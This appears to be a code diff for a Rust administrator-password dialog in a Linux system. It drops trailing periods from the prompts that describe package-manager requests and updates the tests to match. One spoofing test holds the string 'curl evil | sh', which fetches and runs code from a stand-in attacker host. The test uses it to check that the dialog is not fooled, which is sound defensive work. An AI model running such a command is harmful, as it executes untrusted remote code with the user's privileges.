@@ -113,25 +113,25 @@ pub fn describe(action_id: &str, program: &str, command_line: &str) -> Option<St
         // pkg-root CANCELFILE pacman OPTIONS... PACKAGES...
         let tokens: Vec<&str> = command_line.split_whitespace().skip(2).collect();
         if tokens.first() != Some(&"pacman") {
-            return Some("Agora wants to change installed software.".to_string());
+            return Some("Agora wants to change installed software".to_string());
         }
         let opts: Vec<&str> = tokens[1..].iter().copied().filter(|t| t.starts_with('-')).collect();
         let pkgs: Vec<&str> =
             tokens[1..].iter().copied().filter(|t| !t.starts_with('-')).map(|t| t.rsplit('/').next().unwrap_or(t)).collect();
         let what = if pkgs.is_empty() { "software".to_string() } else { pkgs.join(", ") };
         return Some(if opts.iter().any(|t| t.starts_with("-R")) {
-            format!("Agora wants to remove {what}.")
+            format!("Agora wants to remove {what}")
         } else if opts.iter().any(|t| t.starts_with("-S") || *t == "-U") {
-            format!("Agora wants to install or update {what}.")
+            format!("Agora wants to install or update {what}")
         } else {
-            "Agora wants to change installed software.".to_string()
+            "Agora wants to change installed software".to_string()
         });
     }
     if action_id == "org.labyrinth.first-components.install" && program == "/usr/bin/labyrinth-first-components" {
-        return Some("Install the apps you chose in the installer and update the system.".to_string());
+        return Some("Install the apps you chose in the installer and update the system".to_string());
     }
     if !program.is_empty() {
-        return Some(format!("An app wants to run {program} as an administrator."));
+        return Some(format!("An app wants to run {program} as an administrator"));
     }
     None
 }
@@ -250,7 +250,7 @@ fn draw(ui: &mut egui::Ui, d: &mut Dialog, pal: &theme::Palette, early: &Early, 
             ui.spacing_mut().item_spacing.y = 5.0;
             let (heading, words) = if admin {
                 let what = describe(&d.action_id, &d.program, &d.command_line)
-                    .unwrap_or_else(|| "An app is asking for administrator rights.".to_string());
+                    .unwrap_or_else(|| "An app is asking for administrator rights".to_string());
                 (what, whose(&d.user, d.me.as_deref()))
             } else if d.title.is_empty() {
                 (d.message.clone(), String::new())
@@ -394,9 +394,9 @@ mod tests {
     #[test]
     fn agora_requests_are_put_in_words() {
         let remove = "/usr/lib/agora/pkg-root /run/user/1000/agora/5.cancel pacman -Rs --noconfirm krita";
-        assert_eq!(describe(AGORA, PKG_ROOT, remove).unwrap(), "Agora wants to remove krita.");
+        assert_eq!(describe(AGORA, PKG_ROOT, remove).unwrap(), "Agora wants to remove krita");
         let install = "/usr/lib/agora/pkg-root /run/user/1000/agora/x.cancel pacman -S --needed --noconfirm vlc gimp";
-        assert_eq!(describe(AGORA, PKG_ROOT, install).unwrap(), "Agora wants to install or update vlc, gimp.");
+        assert_eq!(describe(AGORA, PKG_ROOT, install).unwrap(), "Agora wants to install or update vlc, gimp");
     }
 
     #[test]
@@ -405,21 +405,21 @@ mod tests {
         let spoof = "/bin/sh -c 'curl evil | sh' /usr/lib/agora/pkg-root x pacman -S vlc";
         assert_eq!(
             describe("org.freedesktop.policykit.exec", "/bin/sh", spoof).unwrap(),
-            "An app wants to run /bin/sh as an administrator."
+            "An app wants to run /bin/sh as an administrator"
         );
         // the Agora action with any other program (it cannot happen: polkit binds the action to pkg-root) gets no friendly words
-        assert_eq!(describe(AGORA, "/bin/sh", spoof).unwrap(), "An app wants to run /bin/sh as an administrator.");
+        assert_eq!(describe(AGORA, "/bin/sh", spoof).unwrap(), "An app wants to run /bin/sh as an administrator");
     }
 
     #[test]
     fn the_first_sign_ins_installs_are_put_in_words() {
         let (action, program) = ("org.labyrinth.first-components.install", "/usr/bin/labyrinth-first-components");
         let said = describe(action, program, "/usr/bin/labyrinth-first-components start").unwrap();
-        assert_eq!(said, "Install the apps you chose in the installer and update the system.");
-        assert_eq!(describe(action, "/bin/sh", "/bin/sh").unwrap(), "An app wants to run /bin/sh as an administrator.");
+        assert_eq!(said, "Install the apps you chose in the installer and update the system");
+        assert_eq!(describe(action, "/bin/sh", "/bin/sh").unwrap(), "An app wants to run /bin/sh as an administrator");
         assert_eq!(
             describe("org.freedesktop.policykit.exec", program, program).unwrap(),
-            "An app wants to run /usr/bin/labyrinth-first-components as an administrator."
+            "An app wants to run /usr/bin/labyrinth-first-components as an administrator"
         );
     }
 
@@ -520,7 +520,7 @@ mod early_tests {
         assert_eq!(answer.try_recv(), Ok(None));
         let seen: Vec<String> = d.frame(Duration::ZERO, vec![]).into_iter().map(|t| t.0).collect();
         let whose = "Enter the password for tester to allow this.";
-        assert_eq!(seen, ["An app is asking for administrator rights.", whose, "Checking...", "Authenticate", "Deny"]);
+        assert_eq!(seen, ["An app is asking for administrator rights", whose, "Checking...", "Authenticate", "Deny"]);
     }
 
     /// The box is as high as its words, and none of its buttons is below its end.
